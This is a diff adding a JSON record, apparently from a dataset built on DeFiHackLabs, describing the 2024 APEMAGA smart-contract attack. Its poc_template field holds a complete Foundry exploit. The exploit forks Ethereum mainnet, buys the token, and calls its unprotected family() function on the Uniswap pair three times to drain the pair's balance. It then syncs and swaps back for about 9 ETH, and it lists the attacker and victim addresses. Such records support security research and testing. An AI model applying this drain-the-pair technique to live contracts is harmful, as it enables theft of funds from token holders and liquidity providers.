@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240601_apemaga",
+  "slug": "apemaga_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "APEMAGA",
+  "attack_date": "2024-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "APEMAGA - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Profit : ~9 ETH\n// TX : https://app.blocksec.com/explorer/tx/eth/0x6beb21b53f5b205c088570333ec875b720e333b49657f7026b01ed72b026851e?line=19\n// Attacker : https://etherscan.io/address/0xb297735e9fb3e695ccce3963bfe042f318901ea0\n// Attack Contract : https://etherscan.io/address/0x8de6314058c0b7eea809881d73e69b425c01f0b5#code\n// Vulnerable Contract : https://etherscan.io/address/0x56ff4afd909aa66a1530fe69bf94c74e6d44500c\n// GUY : https://x.com/ChainAegis/status/1806297556852601282\n\ninterface APEMAGA is IERC20 {\n    function family(\n        address account\n    ) external;\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x85705829c2f71EE3c40A7C28f6903e7c797c9433);\n    IUniswapV2Router uniswapv2 = IUniswapV2Router(payable(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D));\n    APEMAGA Apemaga = APEMAGA(0x56FF4AfD909AA66a1530fe69BF94c74e6D44500C);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n\n    function setUp() external {\n        cheats.createSelectFork(\"mainnet\", 20_175_261);\n        deal(address(WETH), address(this), 9 ether);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker WETH before exploit\", WETH.balanceOf(address(this)), 18);\n        attack();\n        emit log_named_decimal_uint(\"[End] Attacker WETH after exploit\", WETH.balanceOf(address(this)), 18);\n    }\n\n    function attack() public {\n        swap_token_to_ExactToken(0.1 ether, address(WETH), address(Apemaga), 8000 ether);\n        // emit log_named_decimal_uint(\"[End] Attacker token before exploit\", Apemaga.balanceOf(address(this)), Apemaga.decimals());\n\n        Apemaga.family(address(Pair));\n        Apemaga.family(address(Pair));\n        Apemaga.family(address(Pair));\n\n        Pair.sync();\n\n        address[] memory addrPath = new address[](2);\n        addrPath[0] = address(Apemaga);\n        addrPath[1] = address(WETH);\n        Apemaga.approve(address(uniswapv2), 99_999_999 ether);\n        uniswapv2.swapExactTokensForTokens(\n            Apemaga.balanceOf(address(this)), 0, addrPath, address(this), type(uint256).max\n        );\n    }\n\n    function swap_token_to_ExactToken(uint256 amount, address a, address b, uint256 amountInMax) public payable {\n        IERC20(a).approve(address(uniswapv2), amountInMax);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        uniswapv2.swapExactETHForTokens{value: amount}(0, path, address(this), block.timestamp + 120);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-06/APEMAGA_exp.sol",
+    "is_unlisted": true
+  }
+}
